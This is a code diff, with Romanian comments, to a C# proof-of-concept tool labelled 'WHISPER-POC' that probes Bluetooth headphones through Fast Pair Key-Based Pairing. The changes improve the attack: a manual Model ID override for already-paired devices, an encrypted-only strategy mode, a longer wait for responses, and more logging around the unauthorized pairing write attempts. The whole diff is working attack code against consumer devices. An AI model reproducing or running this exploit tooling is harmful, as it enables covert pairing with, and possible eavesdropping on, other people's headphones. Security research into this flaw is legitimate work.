@@ -163,6 +163,8 @@ public static class KeyBasedPairingProber
         int maxRetries = 3,
         int responseTimeoutSeconds = 12,
         byte[]? providerPublicKey = null,
+        int? modelId = null,
+        bool encryptedOnly = false,
         CancellationToken ct = default)
     {
         var result = new WhisperPairResult { TargetMac = record.MacAddress };
@@ -274,7 +276,19 @@ public static class KeyBasedPairingProber
             // Model ID-ului citit din caracteristica FE2C1233.
             if (providerPublicKey == null)
             {
-                int? modelId = await TryReadModelIdAsync(charsResult);
+                // Prioritate: Model ID setat manual (--model-id), exact ca pasul
+                // „Set Model ID” din UI-ul harness-ului. Căștile deja împerecheate
+                // nu mai difuzează Model ID-ul de 3 octeți, iar FE2C1233 returnează
+                // 0 octeți prin WinRT, deci citirea automată nu e folosibilă.
+                if (modelId == null)
+                {
+                    modelId = await TryReadModelIdAsync(charsResult);
+                }
+                else
+                {
+                    Console.WriteLine($"  -> [WHISPER-POC] Model ID setat manual: 0x{modelId.Value:X6} ({modelId.Value}).");
+                }
+
                 if (modelId is int id)
                 {
                     var model = FastPairCatalog.Find(LoadCatalog(), id);
@@ -285,8 +299,12 @@ public static class KeyBasedPairingProber
                     }
                     else
                     {
-                        Console.WriteLine($"  -> [WHISPER-POC] Model ID 0x{id:X6} nu e în catalogul de 25 de modele; rămâne doar modul RAW.");
+                        Console.WriteLine($"  -> [WHISPER-POC] Model ID 0x{id:X6} nu e în catalog; rămâne doar modul RAW.");
                     }
+                }
+                else
+                {
+                    Console.WriteLine("  -> [WHISPER-POC] Model ID indisponibil; rămâne doar modul RAW.");
                 }
             }
 
@@ -377,15 +395,18 @@ public static class KeyBasedPairingProber
                 if (providerPublicKey != null)
                     strategies.Add(WhisperPairStrategy.EncryptedSpec);
 
-                strategies.AddRange(new[]
+                if (!encryptedOnly || providerPublicKey == null)
                 {
-                    WhisperPairStrategy.RawKbp,
-                    WhisperPairStrategy.Retroactive,
-                    WhisperPairStrategy.Extended,
-                    WhisperPairStrategy.NoFlags,
-                    WhisperPairStrategy.InitiateBondingOnly,
-                    WhisperPairStrategy.RawWithSeeker
-                });
+                    strategies.AddRange(new[]
+                    {
+                        WhisperPairStrategy.RawKbp,
+                        WhisperPairStrategy.Retroactive,
+                        WhisperPairStrategy.Extended,
+                        WhisperPairStrategy.NoFlags,
+                        WhisperPairStrategy.InitiateBondingOnly,
+                        WhisperPairStrategy.RawWithSeeker
+                    });
+                }
 
                 foreach (var strategy in strategies)
                 {
@@ -436,13 +457,21 @@ public static class KeyBasedPairingProber
                     result.WriteAccepted = true;
                     result.Attempts.Add($"{strategy}: scriere acceptată");
 
+                    // Harness-ul oficial lasă întregul atac să ruleze 25 s
+                    // (toolkit-server/src/index.ts). Pentru cererea conformă
+                    // specificației folosim aceeași fereastră; variantele RAW au
+                    // arătat deja că nu primesc răspuns, deci așteptăm mai puțin.
+                    int waitSeconds = strategy == WhisperPairStrategy.EncryptedSpec
+                        ? Math.Max(responseTimeoutSeconds, 25)
+                        : responseTimeoutSeconds;
+
                     var responseTask = await Task.WhenAny(
                         pending.Task,
-                        Task.Delay(TimeSpan.FromSeconds(responseTimeoutSeconds), ct));
+                        Task.Delay(TimeSpan.FromSeconds(waitSeconds), ct));
 
                     if (responseTask != pending.Task)
                     {
-                        result.Attempts.Add($"{strategy}: fără răspuns în {responseTimeoutSeconds}s");
+                        result.Attempts.Add($"{strategy}: fără răspuns în {waitSeconds}s");
                         continue;
                     }
 
@@ -491,19 +520,35 @@ public static class KeyBasedPairingProber
     {
         var modelChar = charsResult.Characteristics.FirstOrDefault(c =>
             c.Uuid.ToString().Contains("fe2c1233", StringComparison.OrdinalIgnoreCase));
-        if (modelChar == null ||
-            !modelChar.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Read))
+        if (modelChar == null)
+        {
+            Console.WriteLine("  -> [WHISPER-POC] FE2C1233 lipsește; nu pot citi Model ID-ul.");
             return null;
+        }
+        if (!modelChar.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Read))
+        {
+            Console.WriteLine($"  -> [WHISPER-POC] FE2C1233 nu suportă Read ({modelChar.CharacteristicProperties}).");
+            return null;
+        }
 
         try
         {
+            Console.WriteLine("  -> [WHISPER-POC] Citesc Model ID din FE2C1233...");
             var read = await modelChar.ReadValueAsync(BluetoothCacheMode.Uncached);
             if (read.Status != GattCommunicationStatus.Success || read.Value == null)
+            {
+                Console.WriteLine($"  -> [WHISPER-POC] Citirea FE2C1233 a eșuat: status={read.Status}, " +
+                                  $"valoare={(read.Value == null ? "null" : "prezentă")}.");
                 return null;
+            }
 
             byte[] data = read.Value.ToArray();
             if (data.Length < 3)
+            {
+                Console.WriteLine($"  -> [WHISPER-POC] FE2C1233 a returnat {data.Length} octeți: " +
+                                  $"{Convert.ToHexString(data)} — prea puțin pentru Model ID.");
                 return null;
+            }
 
             int little = data[0] | (data[1] << 8) | (data[2] << 16);
             int big = (data[0] << 16) | (data[1] << 8) | data[2];
